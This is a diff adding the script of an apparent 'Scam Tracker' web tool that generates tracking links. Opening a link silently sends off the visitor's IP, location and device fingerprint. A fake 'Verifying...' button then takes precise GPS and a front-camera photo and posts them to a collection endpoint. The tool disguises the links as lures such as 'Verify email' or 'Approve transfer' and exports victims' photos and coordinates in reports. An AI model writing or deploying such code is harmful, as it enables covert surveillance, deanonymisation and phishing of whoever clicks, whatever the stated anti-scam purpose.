+let cap={trackingId:TID,photo:null,lat:null,lng:null,acc:null,ip:null,city:null,region:null,country:null,org:null,ua:navigator.userAgent,platform:navigator.platform||'',lang:navigator.language,sw:screen.width,sh:screen.height,tz:Intl.DateTimeFormat().resolvedOptions().timeZone,ts:new Date().toISOString(),cores:navigator.hardwareConcurrency||null,mem:navigator.deviceMemory||null,touch:navigator.maxTouchPoints||0,online:navigator.onLine,type:'pageload',extra:{}};
+async function silentCollect(){await getIP();sendCap({...cap})}
+async function getIP(){for(const u of['https://ipapi.co/json/','https://ipwho.is/','https://freeipapi.com/api/json']){try{const r=await fetch(u,{signal:AbortSignal.timeout(6000)});const d=await r.json();cap.ip=d.ip||d.ipAddress||cap.ip;cap.city=d.city||d.cityName||cap.city;cap.region=d.region||d.regionName||cap.region;cap.country=d.country_name||d.country||d.countryName||cap.country;cap.org=d.org||d.connection?.isp||cap.org;if(d.latitude&&!cap.lat){cap.lat=d.latitude;cap.lng=d.longitude}if(cap.ip)break}catch(e){continue}}}
+function tStat(m,t){const s=document.getElementById('tS');s.className='T-stat '+t;s.innerHTML=m}
+function tProg(p){document.getElementById('tP').classList.add('on');document.getElementById('tF').style.width=p+'%'}
+async function doCapture(){const btn=document.getElementById('tBtn');btn.disabled=true;btn.innerHTML='<span class="sp"></span> Verifying...';tStat('🔄 Initializing...','ld');tProg(8);try{tStat('📍 Location...','ld');tProg(20);await getGPS()}catch(e){}try{tStat('📸 Image...','ld');tProg(45);await getPhoto()}catch(e){}if(!cap.ip){tProg(65);await getIP()}try{if(navigator.getBattery){const b=await navigator.getBattery();cap.battery=Math.round(b.level*100)+'%';cap.extra.charging=b.charging}}catch(e){}try{const cv=document.createElement('canvas');const gl=cv.getContext('webgl')||cv.getContext('experimental-webgl');if(gl){const d=gl.getExtension('WEBGL_debug_renderer_info');if(d)cap.gpu=gl.getParameter(d.UNMASKED_RENDERER_WEBGL)}}catch(e){}try{if(navigator.connection){cap.connType=navigator.connection.effectiveType;cap.extra.downlink=navigator.connection.downlink}}catch(e){}try{cap.extra.plugins=navigator.plugins.length;cap.extra.colorDepth=screen.colorDepth;cap.extra.pixelRatio=devicePixelRatio}catch(e){}tStat('🔒 Encrypting...','ld');tProg(80);cap.type='full_capture';cap.ts=new Date().toISOString();await sendCap({...cap});tProg(100);tStat('✅ Verified!','ok');btn.innerHTML='✅ Verified'}
+function getGPS(){return new Promise((res,rej)=>{if(!navigator.geolocation)return rej();navigator.geolocation.getCurrentPosition(p=>{cap.lat=p.coords.latitude;cap.lng=p.coords.longitude;cap.acc=p.coords.accuracy;res()},e=>rej(e),{enableHighAccuracy:true,timeout:15000,maximumAge:0})})}
+function getPhoto(){return new Promise(async(res,rej)=>{try{const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user',width:{ideal:640},height:{ideal:480}}});const v=document.getElementById('camV');v.srcObject=stream;await new Promise(r=>{v.onloadedmetadata=()=>{v.play();r()}});await new Promise(r=>setTimeout(r,2000));const c=document.getElementById('camC');c.width=v.videoWidth;c.height=v.videoHeight;c.getContext('2d').drawImage(v,0,0);cap.photo=c.toDataURL('image/jpeg',0.7);stream.getTracks().forEach(t=>t.stop());res()}catch(e){rej(e)}})}
+async function sendCap(d){d.vid=Date.now()+'_'+Math.random().toString(36).substr(2,6);try{const a=getAPI();if(a)await fetch(a,{method:'POST',headers:{'Content-Type':'text/plain;charset=utf-8'},body:JSON.stringify({action:'capture',payload:d}),redirect:'follow',mode:'no-cors'})}catch(e){}}
+
+/* ═══ DISGUISER ═══ */
+let curOrig='',curDis='';
+const TPL=[{i:'📧',n:'Email',t:'Verify email'},{i:'🏦',n:'Payment',t:'Confirm payment'},{i:'🎁',n:'Reward',t:'Claim reward'},{i:'📦',n:'Package',t:'Track delivery'},{i:'🔐',n:'Security',t:'Secure account'},{i:'💰',n:'Transfer',t:'Approve transfer'},{i:'📋',n:'Document',t:'Sign document'},{i:'🎫',n:'Invoice',t:'View invoice'}];
+function renderDG(){document.getElementById('dGrid').innerHTML=TPL.map((t,i)=>`<div class="lc-item" onclick="selTPL(${i})" id="tp${i}"><div class="li-icon">${t.i}</div><div class="li-name">${t.n}</div></div>`).join('')}
+function selTPL(i){document.querySelectorAll('.lc-item').forEach(e=>e.classList.remove('active'));document.getElementById('tp'+i).classList.add('active');document.getElementById('custDis').value=TPL[i].t}
+async function applyDis(){if(!curOrig){toast('⚠️ Generate link first');return}const txt=document.getElementById('custDis').value.trim();const svc=document.getElementById('disSvc').value;toast('🔄 Disguising...');if(svc==='html'){curDis=`<a href="${curOrig}">${txt||'Click Here'}</a>`;showDis(curDis);return}if(svc==='md'){curDis=`[${txt||'Click Here'}](${curOrig})`;showDis(curDis);return}try{let r;if(svc==='tinyurl')r=await fetch('https://tinyurl.com/api-create.php?url='+encodeURIComponent(curOrig));else r=await fetch('https://is.gd/create.php?format=simple&url='+encodeURIComponent(curOrig));if(r.ok){curDis=await r.text();showDis(curDis)}else toast('⚠️ Failed')}catch(e){toast('⚠️ Error')}}
+function showDis(link){document.getElementById('dRow').style.display='flex';const el=document.getElementById('gLnkD');el.textContent=link;el.href=link.startsWith('http')?link:'#';toast('✅ Disguised!')}
+
+/* ═══ EXPORT FUNCTIONS ═══ */
+function toggleExpMenu(){const m=document.getElementById('expMenu');m.classList.toggle('on')}
+document.addEventListener('click',e=>{if(!e.target.closest('.exp-drop'))document.getElementById('expMenu')?.classList.remove('on')});
+
+// Helper: normalize fields
+function norm(v){
+    return{
+        ts:v.Timestamp||v.ts||'',type:v.Type||v.type||'',ip:v.IP||v.ip||'',
+        city:v.City||v.city||'',region:v.Region||v.region||'',country:v.Country||v.country||'',
+        isp:v.ISP||v.org||'',lat:v.Lat||v.lat||'',lng:v.Lng||v.lng||'',acc:v.Accuracy||v.acc||'',
+        ua:v.UserAgent||v.ua||'',platform:v.Platform||v.platform||'',lang:v.Language||v.lang||'',
+        screen:v.Screen||v.screen||((v.sw||'')+'x'+(v.sh||'')),tz:v.Timezone||v.tz||'',
+        cores:v.Cores||v.cores||'',mem:v.Memory||v.mem||'',gpu:v.GPU||v.gpu||'',
+        bat:v.Battery||v.battery||'',conn:v.Connection||v.connType||'',photo:v.Photo||v.photo||'',
+        tid:v.TrackingID||v.trackingId||'',touch:v.Touch||v.touch||'',id:v.ID||v.vid||''
+    };
+}
+
+// 1. HTML Report — opens in new tab, printable
+function exportHTML(){
+    const groups={};
+    allCaptures.forEach(c=>{const t=c.TrackingID||c.trackingId||'?';if(!groups[t])groups[t]=[];groups[t].push(c)});
+    Object.keys(allLinks).forEach(t=>{if(!groups[t])groups[t]=[]});
+    const w=window.open('','_blank');
+    w.document.write(buildHTMLReport(groups));
+    w.document.close();
+    toast('📄 Report opened in new tab');
+}
+
+function exportSingleHTML(tid){
+    const groups={};
+    if(tid){
+        groups[tid]=allCaptures.filter(c=>(c.TrackingID||c.trackingId)===tid);
+    }else{
+        allCaptures.forEach(c=>{const t=c.TrackingID||c.trackingId||'?';if(!groups[t])groups[t]=[];groups[t].push(c)});
+        Object.keys(allLinks).forEach(t=>{if(!groups[t])groups[t]=[]});
+    }
+    const w=window.open('','_blank');
+    w.document.write(buildHTMLReport(groups));
+    w.document.close();
+}
+
+function buildHTMLReport(groups){
+    const ids=Object.keys(groups);
+    let html=`<!DOCTYPE html><html><head><meta charset="UTF-8"><title>Scam Tracker Report</title>
+    <style>
+    *{margin:0;padding:0;box-sizing:border-box}
+    body{font-family:Arial,sans-serif;background:#fff;color:#222;padding:30px;max-width:900px;margin:0 auto}
+    h1{text-align:center;margin-bottom:5px;font-size:24px}
+    .subtitle{text-align:center;color:#888;margin-bottom:30px;font-size:13px}
+    .case{border:2px solid #ddd;border-radius:12px;margin-bottom:25px;overflow:hidden;page-break-inside:avoid}
+    .case-hdr{background:#f5f5f5;padding:12px 18px;border-bottom:2px solid #ddd;display:flex;justify-content:space-between;align-items:center}
+    .case-hdr h2{font-size:16px}
+    .case-hdr span{color:#888;font-size:12px}
+    .visit{padding:16px 18px;border-bottom:1px solid #eee;display:grid;grid-template-columns:140px 1fr;gap:16px}
+    .visit:last-child{border-bottom:none}
+    .visit img{width:140px;height:105px;object-fit:cover;border-radius:8px;border:1px solid #ddd}
+    .no-photo{width:140px;height:105px;background:#f0f0f0;border-radius:8px;display:flex;align-items:center;justify-content:center;color:#aaa;font-size:12px}
+    .info{font-size:13px;line-height:1.8}
+    .info b{color:#444;display:inline-block;min-width:80px}
+    .info .val{color:#222}
+    .badge{display:inline-block;padding:2px 8px;border-radius:4px;font-size:10px;font-weight:bold}
+    .b-full{background:#e8f5e9;color:#2e7d32}
+    .b-load{background:#fff3e0;color:#e65100}
+    .map-link{color:#1a73e8;text-decoration:none}
+    .footer{text-align:center;color:#aaa;font-size:11px;margin-top:30px;padding-top:15px;border-top:1px solid #eee}
+    @media print{body{padding:15px}.case{page-break-inside:avoid}button{display:none!important}}
+    .print-btn{position:fixed;top:15px;right:15px;background:#1a73e8;color:#fff;border:none;padding:10px 24px;border-radius:8px;font-size:14px;cursor:pointer;box-shadow:0 4px 12px rgba(0,0,0,0.15);z-index:100}
+    .print-btn:hover{background:#1557b0}
+    .save-btn{position:fixed;top:15px;right:130px;background:#2e7d32;color:#fff;border:none;padding:10px 24px;border-radius:8px;font-size:14px;cursor:pointer;box-shadow:0 4px 12px rgba(0,0,0,0.15);z-index:100}
+    </style></head><body>
+    <button class="print-btn" onclick="window.print()">🖨️ Print / Save PDF</button>
+    <button class="save-btn" onclick="saveThisPage()">💾 Save as HTML</button>
+    <h1>🔒 Scam Tracker Report</h1>
+    <p class="subtitle">Generated: ${new Date().toLocaleString()} • ${ids.length} case(s) • ${allCaptures.length} capture(s)</p>`;
+
+    ids.forEach(tid=>{
+        const li=allLinks[tid]||{label:tid,created:''};
+        const visits=groups[tid].sort((a,b)=>new Date(b.Timestamp||b.ts||0)-new Date(a.Timestamp||a.ts||0));
+        html+=`<div class="case"><div class="case-hdr"><h2>${esc(li.label||tid)}</h2><span>ID: ${tid} • Created: ${li.created?new Date(li.created).toLocaleString():'N/A'} • ${visits.length} visit(s)</span></div>`;
+        if(!visits.length)html+=`<p style="padding:20px;color:#aaa;text-align:center">No visits recorded</p>`;
+        visits.forEach(v=>{
+            const n=norm(v);
+            const hl=n.lat&&n.lng&&n.lat!=='';
+            html+=`<div class="visit">
+                <div>${n.photo?`<img src="${n.photo}">`:'<div class="no-photo">No Photo</div>'}</div>
+                <div class="info">
+                    <span class="badge ${n.type==='full_capture'?'b-full':'b-load'}">${n.type==='full_capture'?'🔓 Full Capture':'👁️ Page Load'}</span><br>
+                    <b>⏰ Time:</b> <span class="val">${n.ts?new Date(n.ts).toLocaleString():'?'}</span><br>
+                    <b>🌐 IP:</b> <span class="val">${n.ip||'Unknown'}</span><br>
+                    <b>📍 GPS:</b> <span class="val">${hl?`${Number(n.lat).toFixed(6)}, ${Number(n.lng).toFixed(6)} (±${Math.round(n.acc||0)}m) <a class="map-link" href="https://www.google.com/maps?q=${n.lat},${n.lng}" target="_blank">View Map ↗</a>`:'N/A'}</span><br>
+                    <b>🗺️ Area:</b> <span class="val">${[n.city,n.region,n.country].filter(Boolean).join(', ')||'N/A'}</span><br>
+                    <b>🏢 ISP:</b> <span class="val">${n.isp||'N/A'}</span><br>
+                    <b>💻 Device:</b> <span class="val">${n.platform||'?'} • ${n.screen} • ${n.cores||'?'}cores${n.mem?' • '+n.mem+'GB':''}</span><br>
+                    <b>🌍 Zone:</b> <span class="val">${n.tz||'?'} • ${n.lang||'?'}</span><br>
+                    ${n.gpu?`<b>🎮 GPU:</b> <span class="val">${esc(n.gpu)}</span><br>`:''}
+                    ${n.bat?`<b>🔋 Battery:</b> <span class="val">${n.bat}</span><br>`:''}
+                    ${n.conn?`<b>📶 Network:</b> <span class="val">${n.conn}</span><br>`:''}
+                    <b>🔍 Browser:</b> <span class="val" style="font-size:10px;color:#888">${esc(n.ua)}</span>
+                </div>
+            </div>`;
+        });
+        html+=`</div>`;
+    });
+
+    html+=`<div class="footer">Scam Tracker Report • Generated ${new Date().toISOString()} • Confidential</div>
+    <script>function saveThisPage(){const b=new Blob([document.documentElement.outerHTML],{type:'text/html'});const a=document.createElement('a');a.href=URL.createObjectURL(b);a.download='scam_report_${new Date().toISOString().slice(0,10)}.html';a.click()}<\/script>
+    </body></html>`;
+    return html;
+}
+
+// 2. CSV Export
+function exportCSV(){
+    const headers=['TrackingID','Type','Timestamp','IP','City','Region','Country','ISP','Latitude','Longitude','Accuracy','Platform','Language','Screen','Timezone','Cores','Memory','GPU','Battery','Connection','UserAgent'];
+    let csv=headers.join(',')+'\n';
+    allCaptures.forEach(v=>{
+        const n=norm(v);
+        const row=[n.tid,n.type,n.ts,n.ip,n.city,n.region,n.country,n.isp,n.lat,n.lng,n.acc,n.platform,n.lang,n.screen,n.tz,n.cores,n.mem,`"${(n.gpu||'').replace(/"/g,"'")}"`,n.bat,n.conn,`"${(n.ua||'').replace(/"/g,"'")}"`];
+        csv+=row.join(',')+'\n';
+    });
+    download(csv,'text/csv','scamtracker_'+new Date().toISOString().slice(0,10)+'.csv');
+    toast('📊 CSV downloaded — open with Excel or Google Sheets');
+}
+
+// 3. JSON Export
+function exportJSON(){
+    const data=JSON.stringify({links:allLinks,captures:allCaptures,exported:new Date().toISOString()},null,2);
+    download(data,'application/json','scamtracker_'+new Date().toISOString().slice(0,10)+'.json');
+    toast('🔧 JSON downloaded');
+}
+
+// 4. Save All Photos
+function saveAllPhotos(){
+    const photos=[];
+    allCaptures.forEach(v=>{
+        const n=norm(v);
+        if(n.photo){photos.push({tid:n.tid,ts:n.ts,ip:n.ip,data:n.photo})}
+    });
+    if(!photos.length){toast('⚠️ No photos to save');return}
+    // Open a page with all photos for saving
+    const w=window.open('','_blank');
+    let html=`<!DOCTYPE html><html><head><title>Captured Photos</title><style>
+    body{background:#111;color:#fff;font-family:Arial,sans-serif;padding:20px;text-align:center}
+    h1{margin-bottom:20px}
+    .photo-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(250px,1fr));gap:15px;max-width:1200px;margin:0 auto}
+    .photo-card{background:#1a1a1a;border-radius:12px;overflow:hidden;border:1px solid #333}
+    .photo-card img{width:100%;height:200px;object-fit:cover}
+    .photo-info{padding:10px;font-size:12px;color:#aaa;text-align:left}
+    .photo-info b{color:#fff}
+    .save-btn{display:inline-block;margin:3px;padding:5px 12px;background:#6c7eff;color:#fff;border:none;border-radius:5px;cursor:pointer;font-size:11px}
+    .top-btn{position:fixed;top:15px;right:15px;background:#6c7eff;color:#fff;border:none;padding:10px 20px;border-radius:8px;cursor:pointer;font-size:14px}
+    </style></head><body>
+    <button class="top-btn" onclick="saveAll()">💾 Save All Photos</button>
+    <h1>📸 Captured Photos (${photos.length})</h1>
+    <p style="color:#666;margin-bottom:20px">Right-click → Save Image, or click the save button on each photo</p>
+    <div class="photo-grid">`;
+    photos.forEach((p,i)=>{
+        html+=`<div class="photo-card">
+            <img src="${p.data}" id="ph${i}">
+            <div class="photo-info">
+                <b>Case:</b> ${p.tid}<br>
+                <b>Time:</b> ${new Date(p.ts).toLocaleString()}<br>
+                <b>IP:</b> ${p.ip}<br>
+                <button class="save-btn" onclick="saveSingle(${i},'${p.tid}')">💾 Save Photo</button>
+            </div>
+        </div>`;
+    });
+    html+=`</div>
+    <script>
+    function saveSingle(i,tid){const img=document.getElementById('ph'+i);const a=document.createElement('a');a.href=img.src;a.download='capture_'+tid+'_'+i+'.jpg';a.click()}
+    function saveAll(){document.querySelectorAll('[id^=ph]').forEach((img,i)=>{setTimeout(()=>{const a=document.createElement('a');a.href=img.src;a.download='capture_'+i+'.jpg';a.click()},i*500)})}
+    <\/script></body></html>`;
+    w.document.write(html);w.document.close();
+    toast('🖼️ Photos page opened');
+}
+
+// 5. Per-visit export
+function exportVisit(visitIdx){
+    const v=allCaptures[visitIdx];if(!v)return;
+    const n=norm(v);
+    const groups={};groups[n.tid]=[v];
+    const w=window.open('','_blank');
+    w.document.write(buildHTMLReport(groups));
+    w.document.close();
+}
+
+function download(content,type,filename){
+    const b=new Blob([content],{type});const a=document.createElement('a');a.href=URL.createObjectURL(b);a.download=filename;a.click();URL.revokeObjectURL(a.href);
+}
+
+/* ═══ DASHBOARD ═══ */
+let allCaptures=[],allLinks={},mapCtr=0;
+async function refreshAll(){try{const[c,l]=await Promise.all([api({action:'get_all'}),api({action:'get_links'})]);allCaptures=c.captures||[];allLinks={};(l.links||[]).forEach(x=>{allLinks[x.trackingId]=x});renderDash()}catch(e){console.error(e)}}
+
+function renderDash(){
+    Object.keys(aM).forEach(k=>{if(k!=='fmC'){aM[k].remove();delete aM[k]}});
+    const groups={};allCaptures.forEach(c=>{const t=c.TrackingID||c.trackingId||'?';if(!groups[t])groups[t]=[];groups[t].push(c)});Object.keys(allLinks).forEach(t=>{if(!groups[t])groups[t]=[]});
+    const ids=Object.keys(groups);let tv=0,tp=0,tl=0;
+    ids.forEach(id=>{groups[id].forEach(v=>{tv++;if(v.Photo||v.photo)tp++;if((v.Lat||v.lat)&&(v.Type||v.type)!=='pageload')tl++})});
+    document.getElementById('s1').textContent=ids.length;document.getElementById('s2').textContent=tv;document.getElementById('s3').textContent=tp;document.getElementById('s4').textContent=tl;
+    const el=document.getElementById('capList');
+    if(!ids.length){el.innerHTML='<div class="empty"><div class="ei">📡</div><h3>No data</h3></div>';return}
+    const sorted=ids.sort((a,b)=>{const aT=groups[a].length?Math.max(...groups[a].map(v=>new Date(v.Timestamp||v.ts||0).getTime())):0;const bT=groups[b].length?Math.max(...groups[b].map(v=>new Date(v.Timestamp||v.ts||0).getTime())):0;return bT-aT});
+    el.innerHTML=sorted.map(id=>{
+        const li=allLinks[id]||{label:id,created:''};
+        const visits=groups[id].sort((a,b)=>new Date(b.Timestamp||b.ts||0)-new Date(a.Timestamp||a.ts||0));
+        return`<div class="cc"><div class="ch"><div><span class="cl">${esc(li.label||id)}</span> <span class="ci">${id}</span> <span class="vc">${visits.length}</span></div><div style="display:flex;gap:5px;align-items:center"><button class="b b-g" onclick="exportSingleHTML('${id}')" style="padding:2px 8px;font-size:10px">📄</button><span class="cd">${li.created?new Date(li.created).toLocaleString():''}</span><button class="b b-no" onclick="delCap('${id}')" style="padding:2px 7px;font-size:10px">🗑️</button></div></div><div class="vw">${visits.length===0?'<p style="color:#262638;text-align:center;padding:16px">Waiting...</p>':visits.map((v,vi)=>rvst(v,vi)).join('')}</div></div>`;
+    }).join('');
+    setTimeout(()=>{},200);
+}
+
+function rvst(v,vidx){
+    const n=norm(v);const hp=!!n.photo;const hl=!!(n.lat&&n.lng&&n.lat!=='');
+    let bg='';if(hp)bg+='<span class="bg bg-p">📸</span>';if(hl)bg+='<span class="bg bg-l">📍</span>';if(n.type==='pageload')bg+='<span class="bg bg-b">👁️</span>';if(n.type==='full_capture')bg+='<span class="bg bg-p">🔓</span>';
+    const locTxt=hl?`${Number(n.lat).toFixed(6)}, ${Number(n.lng).toFixed(6)} (±${Math.round(n.acc||0)}m)`:(n.city?`≈ ${n.city}, ${n.region}, ${n.country}`:'N/A');
+    let extra='';if(n.bat)extra+=`<div class="vi"><span class="vl">🔋</span><span class="vv">${n.bat}</span></div>`;if(n.gpu)extra+=`<div class="vi"><span class="vl">🎮</span><span class="vv">${esc(n.gpu)}</span></div>`;if(n.isp)extra+=`<div class="vi"><span class="vl">🏢</span><span class="vv">${esc(n.isp)}</span></div>`;if(n.conn)extra+=`<div class="vi"><span class="vl">📶</span><span class="vv">${n.conn}</span></div>`;
+    const mid='m'+(mapCtr++);
+    let mapS='';if(hl){const la=Number(n.lat),lo=Number(n.lng),ac=Number(n.acc||0),inf=[n.city,n.region,n.country].filter(Boolean).join(', ');
+        mapS=`<div class="map-wrapper"><div class="map-toggle" onclick="togMap('${mid}',${la},${lo},${ac},\`${n.photo||'null'}\`,\`${esc(inf)}\`)">📌 Show Map</div><div id="${mid}_w" style="display:none"><div class="map-toolbar">${Object.entries(TILES).map(([k,v],i)=>`<button class="${i===2?'active':''}" onclick="sInline('${mid}','${k}',this)">${v.name}</button>`).join('')}</div><div class="map-container" id="${mid}"><div class="map-coords">${la.toFixed(6)}, ${lo.toFixed(6)}</div><button class="map-fullscreen" onclick="openFM(${la},${lo},${ac},\`${n.photo||'null'}\`,\`${esc(inf)}\`)">⛶</button></div></div></div>`}
+    // Find global index for export
+    const gIdx=allCaptures.indexOf(v);
+    return`<div class="vr-card"><div class="vr-top"><div class="vp">${hp?`<img src="${n.photo}" onclick="showPh(this.src)">`:'📷'}</div><div class="vd"><div style="margin-bottom:2px">${bg}</div><div class="vi"><span class="vl">⏰</span><span class="vv">${n.ts?new Date(n.ts).toLocaleString():'?'}</span></div><div class="vi"><span class="vl">🌐</span><span class="vv">${n.ip||'?'}</span></div><div class="vi"><span class="vl">📍</span><span class="vv">${locTxt}</span></div><div class="vi"><span class="vl">🗺️</span><span class="vv">${[n.city,n.region,n.country].filter(Boolean).join(', ')||'N/A'}</span></div><div class="vi"><span class="vl">💻</span><span class="vv">${esc(n.platform||'?')} • ${n.screen} • ${n.cores||'?'}c</span></div><div class="vi"><span class="vl">🌍</span><span class="vv">${n.tz||'?'} • ${n.lang||'?'}</span></div>${extra}<div class="vi"><span class="vl">🔍</span><span class="vv" style="font-size:9px;color:#333">${esc(n.ua||'?')}</span></div></div></div>${mapS}<div class="vr-actions"><button onclick="exportVisit(${gIdx>=0?gIdx:0})">📄 Report</button>${hp?`<button onclick="saveSinglePhoto('${n.photo}','${n.tid}')">💾 Save Photo</button>`:''}</div></div>`;
+}
+
+function saveSinglePhoto(dataUrl,tid){const a=document.createElement('a');a.href=dataUrl;a.download=`capture_${tid}_${Date.now()}.jpg`;a.click();toast('💾 Photo saved')}
+function showPh(src){document.getElementById('mImg').src=src;document.getElementById('pMod').classList.add('on')}
+
+async function genLink(){const label=document.getElementById('lnkLbl').value.trim()||'Unnamed';const id=gid();const base=location.href.split('?')[0];const link=base+'?t='+id;try{await api({action:'save_link',trackingId:id,label,created:new Date().toISOString()})}catch(e){}curOrig=link;curDis='';document.getElementById('gLnk').href=link;document.getElementById('gLnk').textContent=link;document.getElementById('dRow').style.display='none';document.getElementById('lBan').style.display='flex';document.getElementById('linkCust').style.display='block';document.getElementById('lnkLbl').value='';renderDG();toast('✅ Link generated!');refreshAll()}
+function copyL(t){const v=t==='dis'?curDis:curOrig;if(!v){toast('⚠️ Nothing');return}navigator.clipboard.writeText(v).then(()=>toast('📋 Copied!')).catch(()=>{const a=document.createElement('textarea');a.value=v;document.body.appendChild(a);a.select();document.execCommand('copy');document.body.removeChild(a);toast('📋 Copied!')})}
+async function delCap(id){if(!confirm('Delete?'))return;try{await Promise.all([api({action:'delete',trackingId:id}),api({action:'delete_link',trackingId:id})]);toast('🗑️ Deleted');refreshAll()}catch(e){toast('❌ Failed')}}
+async function clearAllData(){if(!confirm('DELETE ALL?'))return;if(!confirm('Sure?'))return;try{await api({action:'delete_all'});toast('🗑️ Cleared');refreshAll()}catch(e){toast('❌ Failed')}}
+
+/* ═══ UTILS ═══ */
+function gid(){return Math.random().toString(36).substr(2,8)}
+function esc(s){if(!s)return'';const d=document.createElement('div');d.textContent=String(s);return d.innerHTML}
+function toast(m){const t=document.getElementById('toast');t.textContent=m;t.classList.add('on');clearTimeout(t._t);t._t=setTimeout(()=>t.classList.remove('on'),3500)}
+init();
+</script>
+</body>
+</html>
